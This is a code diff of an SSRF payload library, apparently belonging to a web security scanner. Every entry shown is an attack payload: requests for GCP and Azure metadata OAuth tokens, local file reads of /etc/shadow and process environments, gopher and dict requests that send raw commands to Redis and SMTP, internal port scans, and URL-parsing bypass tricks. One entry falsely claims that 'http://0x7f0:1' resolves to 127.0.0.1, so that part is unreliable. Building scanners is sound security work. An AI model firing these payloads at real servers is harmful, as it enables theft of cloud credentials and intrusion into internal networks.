+    contentIndicators: [/instance-id/i, /image-id/i, /zone-id/i, /owner-id/i]
+  },
 
-  // GCP Metadata
-  { id: 'GCP-META-001', payload: 'http://metadata.google.internal/computeMetadata/v1/', category: 'cloud-metadata', subcategory: 'gcp-base', targetHost: 'metadata.google.internal', description: 'GCP metadata base', severity: 'critical', bypassTechnique: 'dns-rebinding', expectedBehavior: 'GCP metadata' },
-  { id: 'GCP-META-002', payload: 'http://metadata.google.internal/computeMetadata/v1/project/id', category: 'cloud-metadata', subcategory: 'gcp-project-id', targetHost: 'metadata.google.internal', description: 'Project ID', severity: 'high', bypassTechnique: 'dns-rebinding', expectedBehavior: 'Project ID' },
-  { id: 'GCP-META-003', payload: 'http://metadata.google.internal/computeMetadata/v1/project/name', category: 'cloud-metadata', subcategory: 'gcp-project-name', targetHost: 'metadata.google.internal', description: 'Project name', severity: 'medium', bypassTechnique: 'dns-rebinding', expectedBehavior: 'Project name' },
-  { id: 'GCP-META-004', payload: 'http://metadata.google.internal/computeMetadata/v1/instance/id', category: 'cloud-metadata', subcategory: 'gcp-instance-id', targetHost: 'metadata.google.internal', description: 'Instance ID', severity: 'high', bypassTechnique: 'dns-rebinding', expectedBehavior: 'Instance ID' },
-  { id: 'GCP-META-005', payload: 'http://metadata.google.internal/computeMetadata/v1/instance/hostname', category: 'cloud-metadata', subcategory: 'gcp-hostname', targetHost: 'metadata.google.internal', description: 'Hostname', severity: 'medium', bypassTechnique: 'dns-rebinding', expectedBehavior: 'Hostname' },
-  { id: 'GCP-META-006', payload: 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token', category: 'cloud-metadata', subcategory: 'gcp-token', targetHost: 'metadata.google.internal', description: 'Service account token', severity: 'critical', bypassTechnique: 'dns-rebinding', expectedBehavior: 'OAuth token' },
-  { id: 'GCP-META-007', payload: 'http://169.254.169.254/computeMetadata/v1/', category: 'cloud-metadata', subcategory: 'gcp-link-local', targetHost: '169.254.169.254', description: 'GCP link-local fallback', severity: 'critical', bypassTechnique: 'link-local', expectedBehavior: 'GCP metadata' },
+  // ==========================================================================
+  // PRIVATE NETWORK SCANNING - RFC1918 Addresses
+  // ==========================================================================
+  {
+    id: 'ssrf-private-001',
+    payload: 'http://10.0.0.1',
+    category: 'private-network',
+    subcategory: 'class-a',
+    targetHost: '10.0.0.1',
+    description: 'RFC1918 Class A private network',
+    severity: 'high',
+    bypassTechnique: 'private-ip',
+    expectedBehavior: 'Internal network access',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-private-002',
+    payload: 'http://10.0.0.1:8080',
+    category: 'private-network',
+    subcategory: 'class-a-port',
+    targetHost: '10.0.0.1',
+    targetPort: 8080,
+    description: 'Class A with common service port',
+    severity: 'high',
+    bypassTechnique: 'private-ip-port',
+    expectedBehavior: 'Internal web service probe',
+    isBlind: true,
+    expectedDelayMs: 3000
+  },
+  {
+    id: 'ssrf-private-003',
+    payload: 'http://172.16.0.1',
+    category: 'private-network',
+    subcategory: 'class-b',
+    targetHost: '172.16.0.1',
+    description: 'RFC1918 Class B private network',
+    severity: 'high',
+    bypassTechnique: 'private-ip',
+    expectedBehavior: 'Internal network access',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-private-004',
+    payload: 'http://172.16.0.1:3306',
+    category: 'private-network',
+    subcategory: 'class-b-mysql',
+    targetHost: '172.16.0.1',
+    targetPort: 3306,
+    description: 'Class B MySQL port probe',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Database service fingerprinting',
+    isBlind: true,
+    expectedDelayMs: 3000,
+    contentIndicators: [/mysql/i, /5\.\d+\.\d+/, /protocol.*10/i]
+  },
+  {
+    id: 'ssrf-private-005',
+    payload: 'http://192.168.0.1',
+    category: 'private-network',
+    subcategory: 'class-c',
+    targetHost: '192.168.0.1',
+    description: 'RFC1918 Class C private network',
+    severity: 'high',
+    bypassTechnique: 'private-ip',
+    expectedBehavior: 'Internal network access (common gateway)',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-private-006',
+    payload: 'http://192.168.1.1',
+    category: 'private-network',
+    subcategory: 'router-gateway',
+    targetHost: '192.168.1.1',
+    description: 'Common router/gateway address',
+    severity: 'high',
+    bypassTechnique: 'private-ip',
+    expectedBehavior: 'Router admin panel access',
+    isBlind: false,
+    contentIndicators: [/router/i, /admin/i, /login/i, /password/i, /wan/i, /lan/i]
+  },
+  {
+    id: 'ssrf-private-007',
+    payload: 'http://192.168.1.1:8080',
+    category: 'private-network',
+    subcategory: 'router-alt-port',
+    targetHost: '192.168.1.1',
+    targetPort: 8080,
+    description: 'Router alternative admin port',
+    severity: 'medium',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Alternative router interface',
+    isBlind: true,
+    expectedDelayMs: 2500
+  },
 
-  // Azure Instance Metadata
-  { id: 'AZURE-META-001', payload: 'http://169.254.169.254/metadata/instance?api-version=2021-02-01', category: 'cloud-metadata', subcategory: 'azure-instance', targetHost: '169.254.169.254', description: 'Azure instance metadata', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Azure VM info' },
-  { id: 'AZURE-META-002', payload: 'http://169.254.169.254/metadata/instance/compute?api-version=2021-02-01', category: 'cloud-metadata', subcategory: 'azure-compute', targetHost: '169.254.169.254', description: 'Azure compute info', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Compute details' },
-  { id: 'AZURE-META-003', payload: 'http://169.254.169.254/metadata/instance/network?api-version=2021-02-01', category: 'cloud-metadata', subcategory: 'azure-network', targetHost: '169.254.169.254', description: 'Azure network info', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Network config' },
-  { id: 'AZURE-META-004', payload: 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/', category: 'cloud-metadata', subcategory: 'azure-token', targetHost: '169.254.169.254', description: 'Azure managed identity token', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'OAuth token' },
+  // ==========================================================================
+  // COMMON INTERNAL SERVICE PORTS
+  // ==========================================================================
+  {
+    id: 'ssrf-port-001',
+    payload: 'http://127.0.0.1:6379',
+    category: 'internal-services',
+    subcategory: 'redis',
+    targetHost: '127.0.0.1',
+    targetPort: 6379,
+    description: 'Redis database server',
+    severity: 'critical',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Redis service info disclosure',
+    isBlind: false,
+    contentIndicators: [/redis_version/i, /# Server/i, /redis_bits/i, /NOAUTH/i]
+  },
+  {
+    id: 'ssrf-port-002',
+    payload: 'http://127.0.0.1:3306',
+    category: 'internal-services',
+    subcategory: 'mysql',
+    targetHost: '127.0.0.1',
+    targetPort: 3306,
+    description: 'MySQL/MariaDB database',
+    severity: 'critical',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Database protocol handshake',
+    isBlind: false,
+    contentIndicators: [/mysql/i, /5\.\d+\.\d+/, /8\.\d+\.\d+/, /host .*is not allowed/i]
+  },
+  {
+    id: 'ssrf-port-003',
+    payload: 'http://127.0.0.1:5432',
+    category: 'internal-services',
+    subcategory: 'postgresql',
+    targetHost: '127.0.0.1',
+    targetPort: 5432,
+    description: 'PostgreSQL database',
+    severity: 'critical',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'PostgreSQL protocol response',
+    isBlind: false,
+    contentIndicators: [/postgresql/i, /3\.0/i, /authentication/i, /md5/i]
+  },
+  {
+    id: 'ssrf-port-004',
+    payload: 'http://127.0.0.1:27017',
+    category: 'internal-services',
+    subcategory: 'mongodb',
+    targetHost: '127.0.0.1',
+    targetPort: 27017,
+    description: 'MongoDB database',
+    severity: 'critical',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'MongoDB wire protocol',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-port-005',
+    payload: 'http://127.0.0.1:9200',
+    category: 'internal-services',
+    subcategory: 'elasticsearch',
+    targetHost: '127.0.0.1',
+    targetPort: 9200,
+    description: 'Elasticsearch REST API',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Elasticsearch cluster info',
+    isBlind: false,
+    contentIndicators: [/cluster_name/i, /"name"/i, /"version"/i, /"status"/i, /elasticsearch/i]
+  },
+  {
+    id: 'ssrf-port-006',
+    payload: 'http://127.0.0.1:9090',
+    category: 'internal-services',
+    subcategory: 'prometheus',
+    targetHost: '127.0.0.1',
+    targetPort: 9090,
+    description: 'Prometheus monitoring',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Metrics dashboard access',
+    isBlind: false,
+    contentIndicators: [/prometheus/i, /metrics/i, /targets/i, /alerts/i, /graph/i]
+  },
+  {
+    id: 'ssrf-port-007',
+    payload: 'http://127.0.0.1:11211',
+    category: 'internal-services',
+    subcategory: 'memcached',
+    targetHost: '127.0.0.1',
+    targetPort: 11211,
+    description: 'Memcached cache server',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Cache stats exposure',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-port-008',
+    payload: 'http://127.0.0.1:5672',
+    category: 'internal-services',
+    subcategory: 'rabbitmq',
+    targetHost: '127.0.0.1',
+    targetPort: 5672,
+    description: 'RabbitMQ message broker',
+    severity: 'medium',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'AMQP protocol handshake',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-port-009',
+    payload: 'http://127.0.0.1:8500',
+    category: 'internal-services',
+    subcategory: 'consul',
+    targetHost: '127.0.0.1',
+    targetPort: 8500,
+    description: 'Consul service discovery',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Service catalog exposure',
+    isBlind: false,
+    contentIndicators: [/consul/i, /services/i, /nodes/i, /health/i]
+  },
+  {
+    id: 'ssrf-port-010',
+    payload: 'http://127.0.0.1:2379',
+    category: 'internal-services',
+    subcategory: 'etcd',
+    targetHost: '127.0.0.1',
+    targetPort: 2379,
+    description: 'etcd key-value store',
+    severity: 'high',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Kubernetes/Docker config exposure',
+    isBlind: false,
+    contentIndicators: [/etcdserver/i, /cluster/i, /members/i, /version/i]
+  },
+  {
+    id: 'ssrf-port-011',
+    payload: 'http://127.0.0.1:4873',
+    category: 'internal-services',
+    subcategory: 'verdaccio',
+    targetHost: '127.0.0.1',
+    targetPort: 4873,
+    description: 'Verdaccio npm registry',
+    severity: 'medium',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Private npm registry access',
+    isBlind: false,
+    contentIndicators: [/verdaccio/i, /npm/i, /registry/i, /package/i]
+  },
+  {
+    id: 'ssrf-port-012',
+    payload: 'http://127.0.0.1:8081',
+    category: 'internal-services',
+    subcategory: 'nexus',
+    targetHost: '127.0.0.1',
+    targetPort: 8081,
+    description: 'Nexus Repository Manager',
+    severity: 'medium',
+    bypassTechnique: 'port-scan',
+    expectedBehavior: 'Artifact repository access',
+    isBlind: false,
+    contentIndicators: [/nexus/i, /repository/i, /maven/i, /npm/i]
+  },
 
-  // Alibaba Cloud Metadata
-  { id: 'ALIBABA-META-001', payload: 'http://100.100.100.200/latest/meta-data/', category: 'cloud-metadata', subcategory: 'alibaba-base', targetHost: '100.100.100.200', description: 'Alibaba metadata base', severity: 'critical', bypassTechnique: 'none', expectedBehavior: 'Alibaba metadata' },
-  { id: 'ALIBABA-META-002', payload: 'http://100.100.100.200/latest/meta-data/eipv4', category: 'cloud-metadata', subcategory: 'alibaba-eip', targetHost: '100.100.100.200', description: 'Elastic IP', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Public IP' },
-  { id: 'ALIBABA-META-003', payload: 'http://100.100.100.200/latest/meta-data/instance-id', category: 'cloud-metadata', subcategory: 'alibaba-instance-id', targetHost: '100.100.100.200', description: 'Instance ID', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Instance ID' },
-
-  // DigitalOcean / Vultr / Others
-  { id: 'DO-META-001', payload: 'http://169.254.169.254/metadata/v1.json', category: 'cloud-metadata', subcategory: 'digitalocean', targetHost: '169.254.169.254', description: 'DigitalOcean metadata', severity: 'high', bypassTechnique: 'none', expectedBehavior: 'Droplet metadata' },
-  { id: 'VULTR-META-001', payload: 'https://api.vultr.com/internal/metadata', category: 'cloud-metadata', subcategory: 'vultr', targetHost: 'api.vultr.com', description: 'Vultr metadata', severity: 'medium', bypassTechnique: 'none', expectedBehavior: 'Instance metadata' },
+  // ==========================================================================
+  // URL PARSING BYPASS TECHNIQUES
+  // ==========================================================================
+  {
+    id: 'ssrf-bypass-001',
+    payload: 'http://evil.com@127.0.0.1',
+    category: 'bypass',
+    subcategory: 'auth-bypass',
+    targetHost: '127.0.0.1',
+    description: 'Auth section URL bypass (@ symbol)',
+    severity: 'critical',
+    bypassTechnique: 'auth-injection',
+    expectedBehavior: 'Parser uses host after @',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-bypass-002',
+    payload: 'http://evil.com#@127.0.0.1',
+    category: 'bypass',
+    subcategory: 'fragment-bypass',
+    targetHost: '127.0.0.1',
+    description: 'Fragment bypass (#@ trick)',
+    severity: 'high',
+    bypassTechnique: 'fragment-injection',
+    expectedBehavior: 'Fragment ignored by some parsers',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-003',
+    payload: 'http://127.0.0.1%23.evil.com',
+    category: 'bypass',
+    subcategory: 'fragment-trick',
+    targetHost: '127.0.0.1',
+    description: 'Encoded fragment before domain',
+    severity: 'high',
+    bypassTechnique: 'url-encoding',
+    expectedBehavior: '%23 decoded to # after validation',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-004',
+    payload: 'http://127.0.0.1%00.evil.com',
+    category: 'bypass',
+    subcategory: 'null-byte',
+    targetHost: '127.0.0.1',
+    description: 'Null byte injection',
+    severity: 'critical',
+    bypassTechnique: 'null-byte',
+    expectedBehavior: 'String termination at null byte',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i]
+  },
+  {
+    id: 'ssrf-bypass-005',
+    payload: 'http://127.0.0.1:.evil.com',
+    category: 'bypass',
+    subcategory: 'port-confusion',
+    targetHost: '127.0.0.1',
+    description: 'Port confusion with dot',
+    severity: 'medium',
+    bypassTechnique: 'port-obfuscation',
+    expectedBehavior: 'Parser misinterprets port',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-006',
+    payload: 'http://127.0.0.1:/evil.com',
+    category: 'bypass',
+    subcategory: 'empty-port',
+    targetHost: '127.0.0.1',
+    description: 'Empty port with trailing data',
+    severity: 'medium',
+    bypassTechnique: 'port-obfuscation',
+    expectedBehavior: 'Empty port tricks parser',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-007',
+    payload: 'http://127.0.0.1..evil.com',
+    category: 'bypass',
+    subcategory: 'dot-duplication',
+    targetHost: '127.0.0.1',
+    description: 'Double dot DNS traversal',
+    severity: 'medium',
+    bypassTechnique: 'dns-traversal',
+    expectedBehavior: 'DNS resolution quirks',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-008',
+    payload: 'https://127.0.0.1',
+    category: 'bypass',
+    subcategory: 'https-to-http',
+    targetHost: '127.0.0.1',
+    description: 'HTTPS scheme (may downgrade)',
+    severity: 'high',
+    bypassTechnique: 'scheme-switch',
+    expectedBehavior: 'SSL verification bypass',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-009',
+    payload: 'http://127.0.0.1./',
+    category: 'bypass',
+    subcategory: 'trailing-dot',
+    targetHost: '127.0.0.1',
+    description: 'Trailing dot in hostname',
+    severity: 'high',
+    bypassTechnique: 'dns-normalization',
+    expectedBehavior: 'FQDN normalization bypasses filter',
+    isBlind: false,
+    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  },
+  {
+    id: 'ssrf-bypass-010',
+    payload: 'http://127.0.0.1#',
+    category: 'bypass',
+    subcategory: 'trailing-hash',
+    targetHost: '127.0.0.1',
+    description: 'Trailing fragment character',
+    severity: 'medium',
+    bypassTechnique: 'fragment-truncation',
+    expectedBehavior: 'Fragment stripped after check',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-011',
+    payload: 'http://127.0.0.1/',
+    category: 'bypass',
+    subcategory: 'trailing-slash',
+    targetHost: '127.0.0.1',
+    description: 'Trailing slash variation',
+    severity: 'medium',
+    bypassTechnique: 'path-variation',
+    expectedBehavior: 'Path changes parsing behavior',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-012',
+    payload: 'http://127.0.0.1///',
+    category: 'bypass',
+    subcategory: 'multiple-slashes',
+    targetHost: '127.0.0.1',
+    description: 'Multiple path slashes',
+    severity: 'low',
+    bypassTechnique: 'path-obfuscation',
+    expectedBehavior: 'Path normalization issues',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-013',
+    payload: 'http://\\127.0.0.1\\',
+    category: 'bypass',
+    subcategory: 'backslash-host',
+    targetHost: '127.0.0.1',
+    description: 'Backslash as separator (Windows)',
+    severity: 'medium',
+    bypassTechnique: 'os-specific',
+    expectedBehavior: 'Windows path handling',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-014',
+    payload: 'http://127.0.0.1\t.evil.com',
+    category: 'bypass',
+    subcategory: 'tab-injection',
+    targetHost: '127.0.0.1',
+    description: 'Tab character in hostname',
+    severity: 'high',
+    bypassTechnique: 'whitespace-injection',
+    expectedBehavior: 'Tab truncates hostname',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-015',
+    payload: 'http://127.0.0.1\n.evil.com',
+    category: 'bypass',
+    subcategory: 'newline-injection',
+    targetHost: '127.0.0.1',
+    description: 'Newline in hostname (HTTP header split)',
+    severity: 'critical',
+    bypassTechnique: 'header-injection',
+    expectedBehavior: 'CR/LF breaks HTTP parsing',
+    isBlind: false
+  },
+  {
+    id: 'ssrf-bypass-016',
+    payload: 'http://0x7f0:1',
+    category: 'bypass',
+    subcategory: 'shorthand-ipv6',
+    targetHost: '127.0.0.1',
+    description: 'IPv6 shorthand that resolves to 127.0.0.1',
+    severity: 'high',
+    bypassTechnique: 'ipv6-mapping',
+    expectedBehavior: 'IPv4-mapped IPv6 address',
+    isBlind: false
+  },
 
   // ==========================================================================
   // PROTOCOL SMUGGLING
   // ==========================================================================
-  
-  { id: 'PROTO-FILE-001', payload: 'file:///etc/passwd', category: 'protocol-smuggling', subcategory: 'file-passwd', targetHost: '', description: 'Read /etc/passwd', severity: 'critical', bypassTechnique: 'file-protocol', expectedBehavior: 'File contents' },
-  { id: 'PROTO-FILE-002', payload: 'file:///etc/shadow', category: 'protocol-smuggling', subcategory: 'file-shadow', targetHost: '', description: 'Read /etc/shadow', severity: 'critical', bypassTechnique: 'file-protocol', expectedBehavior: 'Shadow file' },
-  { id: 'PROTO-FILE-003', payload: 'file:///etc/hosts', category: 'protocol-smuggling', subcategory: 'file-hosts', targetHost: '', description: 'Read /etc/hosts', severity: 'high', bypassTechnique: 'file-protocol', expectedBehavior: 'Hosts file' },
-  { id: 'PROTO-FILE-004', payload: 'file:///etc/resolv.conf', category: 'protocol-smuggling', subcategory: 'file-resolv', targetHost: '', description: 'DNS config', severity: 'medium', bypassTechnique: 'file-protocol', expectedBehavior: 'DNS servers' },
-  { id: 'PROTO-FILE-005', payload: 'file:///proc/self/environ', category: 'protocol-smuggling', subcategory: 'file-proc-env', targetHost: '', description: 'Process environment', severity: 'critical', bypassTechnique: 'file-protocol', expectedBehavior: 'Env variables' },
-  { id: 'PROTO-FILE-006', payload: 'file:///proc/self/cmdline', category: 'protocol-smuggling', subcategory: 'file-cmdline', targetHost: '', description: 'Process command line', severity: 'high', bypassTechnique: 'file-protocol', expectedBehavior: 'Command args' },
-  { id: 'PROTO-FILE-007', payload: 'file:///var/www/html/config.php', category: 'protocol-smuggling', subcategory: 'file-config', targetHost: '', description: 'Config file read', severity: 'critical', bypassTechnique: 'file-protocol', expectedBehavior: 'PHP config' },
-  { id: 'PROTO-FILE-008', payload: 'file:///C:/Windows/win.ini', category: 'protocol-smuggling', subcategory: 'file-win-ini', targetHost: '', description: 'Windows win.ini', severity: 'high', bypassTechnique: 'file-protocol', expectedBehavior: 'Windows config' },
-  { id: 'PROTO-FILE-009', payload: 'file:///C:/Windows/System32/drivers/etc/hosts', category: 'protocol-smuggling', subcategory: 'file-win-hosts', targetHost: '', description: 'Windows hosts', severity: 'medium', bypassTechnique: 'file-protocol', expectedBehavior: 'Windows hosts' },
-  { id: 'PROTO-FILE-010', payload: 'file:///C:/boot.ini', category: 'protocol-smuggling', subcategory: 'file-boot-ini', targetHost: '', description: 'Windows boot.ini', severity: 'medium', bypassTechnique: 'file-protocol', expectedBehavior: 'Boot config' },
-
-  // Gopher protocol for arbitrary TCP interaction
-  { id: 'PROTO-GOPHER-001', payload: 'gopher://127.0.0.1:6379/_INFO', category: 'protocol-smuggling', subcategory: 'gopher-redis', targetHost: '127.0.0.1', targetPort: 6379, description: 'Redis INFO command', severity: 'critical', bypassTechnique: 'gopher-protocol', expectedBehavior: 'Redis info' },
-  { id: 'PROTO-GOPHER-002', payload: 'gopher://127.0.0.1:3306/_', category: 'protocol-smuggling', subcategory: 'gopher-mysql', targetHost: '127.0.0.1', targetPort: 3306, description: 'MySQL probe', severity: 'high', bypassTechnique: 'gopher-protocol', expectedBehavior: 'MySQL handshake' },
-  { id: 'PROTO-GOPHER-003', payload: 'gopher://127.0.0.1:11211/_stats', category: 'protocol-smuggling', subcategory: 'gopher-memcached', targetHost: '127.0.0.1', targetPort: 11211, description: 'Memcached stats', severity: 'high', bypassTechnique: 'gopher-protocol', expectedBehavior: 'Memcached stats' },
-  { id: 'PROTO-GOPHER-004', payload: 'gopher://127.0.0.1:23/_SSH-2.0-Test', category: 'protocol-smuggling', subcategory: 'gopher-ssh', targetHost: '127.0.0.1', targetPort: 23, description: 'Telnet/SSH probe', severity: 'medium', bypassTechnique: 'gopher-protocol', expectedBehavior: 'Banner grab' },
-  { id: 'PROTO-GOPHER-005', payload: 'gopher://127.0.0.1:25/_HELO test\r\nQUIT\r\n', category: 'protocol-smuggling', subcategory: 'gopher-smtp', targetHost: '127.0.0.1', targetPort: 25, description: 'SMTP probe', severity: 'medium', bypassTechnique: 'gopher-protocol', expectedBehavior: 'SMTP banner' },
-
-  // Dict protocol
-  { id: 'PROTO-DICT-001', payload: 'dict://127.0.0.1:6379/INFO', category: 'protocol-smuggling', subcategory: 'dict-redis', targetHost: '127.0.0.1', targetPort: 6379, description: 'Dict Redis INFO', severity: 'high', bypassTechnique: 'dict-protocol', expectedBehavior: 'Redis info' },
-  { id: 'PROTO-DICT-002', payload: 'dict://127.0.0.1:11211/stats', category: 'protocol-smuggling', subcategory: 'dict-memcached', targetHost: '127.0.0.1', targetPort: 11211, description: 'Dict Memcached stats', severity: 'high', bypassTechnique: 'dict-protocol', expectedBehavior: 'Memcached stats' },
-
-  // HTTP variants
-  { id: 'PROTO-HTTP-001', payload: 'http://127.0.0.1:80/admin', category: 'protocol-smuggling', subcategory: 'http-admin-path', targetHost: '127.0.0.1', targetPort: 80, description: 'Admin path access', severity: 'critical', bypassTechnique: 'path-traversal', expectedBehavior: 'Admin page' },
-  { id: 'PROTO-HTTP-002', payload: 'http://127.0.0.1:8080/api', category: 'protocol-smuggling', subcategory: 'http-api-path', targetHost: '127.0.0.1', targetPort: 8080, description: 'API path access', severity: 'high', bypassTechnique: 'path-traversal', expectedBehavior: 'API response' },
-  { id: 'PROTO-HTTP-003', payload: 'http://127.0.0.1:9090/metrics', category: 'protocol-smuggling', subcategory: 'http-metrics', targetHost: '127.0.0.1', targetPort: 9090, description: 'Prometheus metrics', severity: 'medium', bypassTechnique: 'path-traversal', expectedBehavior: 'Metrics data' },
+  {
+    id: 'ssrf-proto-001',
+    payload: 'file:///etc/passwd',
+    category: 'protocol-smuggling',
+    subcategory: 'file-protocol',
+    targetHost: '',
+    description: 'File protocol - read local files',
+    severity: 'critical',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'Read arbitrary local files',
+    isBlind: false,
+    contentIndicators: [
+      /root:.*:0:0:/, /\/bin\/bash/, /\/bin\/sh/,
+      /daemon:.*:/, /nobody:.*:/
+    ]
+  },
+  {
+    id: 'ssrf-proto-002',
+    payload: 'file:///etc/hosts',
+    category: 'protocol-smuggling',
+    subcategory: 'file-protocol',
+    targetHost: '',
+    description: 'File protocol - hosts file',
+    severity: 'high',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'Read system hosts file',
+    isBlind: false,
+    contentIndicators: [/localhost/i, /127\.0\.0\.1/i, /nameserver/i]
+  },
+  {
+    id: 'ssrf-proto-003',
+    payload: 'file:///etc/shadow',
+    category: 'protocol-smuggling',
+    subcategory: 'file-protocol-shadow',
+    targetHost: '',
+    description: 'File protocol - shadow file (root required)',
+    severity: 'critical',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'Read password hashes',
+    isBlind: false,
+    contentIndicators: [/root:.*:/, /\$[156]\$[a-zA-Z0-9\$\.\/]+/]
+  },
+  {
+    id: 'ssrf-proto-004',
+    payload: 'dict://127.0.0.1:6379/INFO',
+    category: 'protocol-smuggling',
+    subcategory: 'dict-redis',
+    targetHost: '127.0.0.1',
+    targetPort: 6379,
+    description: 'Dict protocol - Redis INFO command',
+    severity: 'critical',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'Extract Redis info via dict://',
+    isBlind: false,
+    contentIndicators: [/redis_version/i, /used_memory/i, /connected_clients/i, /total_commands_processed/i]
+  },
+  {
+    id: 'ssrf-proto-005',
+    payload: 'gopher://127.0.0.1:6379/_INFO',
+    category: 'protocol-smuggling',
+    subcategory: 'gopher-redis',
+    targetHost: '127.0.0.1',
+    targetPort: 6379,
+    description: 'Gopher protocol - Redis command injection',
+    severity: 'critical',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'Send raw Redis commands via gopher',
+    isBlind: false,
+    contentIndicators: [/redis_version/i, /# Server/i, /# Clients/i]
+  },
+  {
+    id: 'ssrf-proto-006',
+    payload: 'gopher://127.0.0.1:25/_HELO%20test',
+    category: 'protocol-smuggling',
+    subcategory: 'gopher-smtp',
+    targetHost: '127.0.0.1',
+    targetPort: 25,
+    description: 'Gopher protocol - SMTP interaction',
+    severity: 'high',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'SMTP server fingerprinting',
+    isBlind: false,
+    contentIndicators: [/220/i, /SMTP/i, /ESMTP/i, /Postfix/i, /Sendmail/i]
+  },
+  {
+    id: 'ssrf-proto-007',
+    payload: 'gopher://127.0.0.1:27017/_',
+    category: 'protocol-smuggling',
+    subcategory: 'gopher-mongodb',
+    targetHost: '127.0.0.1',
+    targetPort: 27017,
+    description: 'Gopher protocol - MongoDB probe',
+    severity: 'high',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'MongoDB raw socket access',
+    isBlind: true,
+    expectedDelayMs: 2000
+  },
+  {
+    id: 'ssrf-proto-008',
+    payload: 'ftp://127.0.0.1:21/',
+    category: 'protocol-smuggling',
+    subcategory: 'ftp-protocol',
+    targetHost: '127.0.0.1',
+    targetPort: 21,
+    description: 'FTP protocol - anonymous login attempt',
+    severity: 'medium',
+    bypassTechnique: 'protocol-change',
+    expectedBehavior: 'FTP service enumeration',
+    isBlind: false,
+    contentIndicators: [/220/i, /FTP/i, /vsftpd/i, /FileZilla/i, /ready/i]
+  },
 
   // ==========================================================================
-  // BYPASS TECHNIQUES
+  // REDIRECT-BASED SSRF
   // ==========================================================================
-  
-  // URL parsing bypasses
-  { id: 'BYPASS-URL-001', payload: 'http://evil.com@127.0.0.1', category: 'bypass', subcategory: 'auth-bypass', targetHost: '127.0.0.1', description: '@ credential bypass', severity: 'critical', bypassTechnique: 'auth-injection', expectedBehavior: 'Connect to 127.0.0.1' },
-  { id: 'BYPASS-URL-002', payload: 'http://evil.com@localhost', category: 'bypass', subcategory: 'auth-bypass-local', targetHost: 'localhost', description: '@ with localhost', severity: 'critical', bypassTechnique: 'auth-injection', expectedBehavior: 'Connect to localhost' },
-  { id: 'BYPASS-URL-003', payload: 'http://google.com#@127.0.0.1', category: 'bypass', subcategory: 'fragment-bypass', targetHost: '127.0.0.1', description: '# fragment bypass', severity: 'high', bypassTechnique: 'fragment-injection', expectedBehavior: 'Fragment ignored' },
-  { id: 'BYPASS-URL-004', payload: 'http://google.com\@127.0.0.1', category: 'bypass', subcategory: 'backslash-auth', targetHost: '127.0.0.1', description: 'Backslash @ bypass', severity: 'high', bypassTechnique: 'backslash-auth', expectedBehavior: 'Parse as auth' },
-  { id: 'BYPASS-URL-005', payload: '//127.0.0.1', category: 'bypass', subcategory: 'protocol-relative', targetHost: '127.0.0.1', description: 'Protocol relative', severity: 'high', bypassTechnique: 'protocol-relative', expectedBehavior: 'Use current protocol' },
-  { id: 'BYPASS-URL-006', payload: '\\127.0.0.1', category: 'bypass', subcategory: 'backslash-path', targetHost: '127.0.0.1', description: 'Backslash path', severity: 'high', bypassTechnique: 'backslash-path', expectedBehavior: 'UNC path (Win)' },
-  { id: 'BYPASS-URL-007', payload: 'http://127.0.0.1%00.evil.com', category: 'bypass', subcategory: 'null-byte-domain', targetHost: '127.0.0.1', description: 'Null byte in domain', severity: 'high', bypassTechnique: 'null-byte', expectedBehavior: 'Truncate at null' },
